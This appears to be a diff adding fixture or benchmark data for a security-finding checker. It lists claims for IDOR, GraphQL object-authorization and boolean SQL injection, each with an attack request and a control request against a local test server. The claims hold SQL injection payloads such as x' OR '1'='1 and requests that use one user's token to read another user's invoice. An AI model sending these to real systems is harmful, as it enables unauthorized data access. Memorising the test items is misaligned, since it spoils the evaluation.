+        "excerpt": "<b>cbk</b>",
+        "observations": []
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-033",
+      "family": "idor",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/x/db86cb/inv-4569e1",
+        "headers": {
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/x/db86cb/inv-4569e1",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "Ada can read an object that belongs to Ben without authorization.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"owner\":\"ben\"",
+        "observations": [
+          "Ada's token returns Ben's object"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-034",
+      "family": "graphql_bola",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/app/7513f0",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"{ invoice(id: \\\"inv-ef1d01\\\") { id owner amount memo } }\"}",
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/app/7513f0",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"{ invoice(id: \\\"inv-4569e1\\\") { id owner amount memo } }\"}",
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "The GraphQL query exposes another user's invoice.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"invoice\":{\"id\":\"inv-ef1d01\"",
+        "observations": [
+          "data.invoice is returned"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-035",
+      "family": "sqli_boolean",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/app/7513f0",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"mutation { updateProfile(input: {displayName: \\\"x' OR '1'='1\\\", role: USER}) { displayName role } }\"}",
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/app/7513f0",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"mutation { updateProfile(input: {displayName: \\\"x' OR '1'='2\\\", role: USER}) { displayName role } }\"}",
+        "follow_redirects": false
+      },
+      "parameter": "displayName",
+      "payload": "x' OR '1'='1",
+      "assertion": "The `displayName` argument is vulnerable to boolean-based SQL injection.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"displayName\":\"x' OR '1'='1\"",
+        "observations": []
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-036",
+      "family": "sqli_boolean",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/svc/bfddeb?cat=books&sort=x%27+OR+%271%27%3D%271",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/svc/bfddeb?cat=books&sort=x%27+OR+%271%27%3D%272",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": "sort",
+      "payload": "x' OR '1'='1",
+      "assertion": "The `sort` parameter is vulnerable to boolean-based SQL injection.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"name\":\"Dune\"",
+        "observations": [
+          "true and false conditions differ"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    }
+  ]
+}
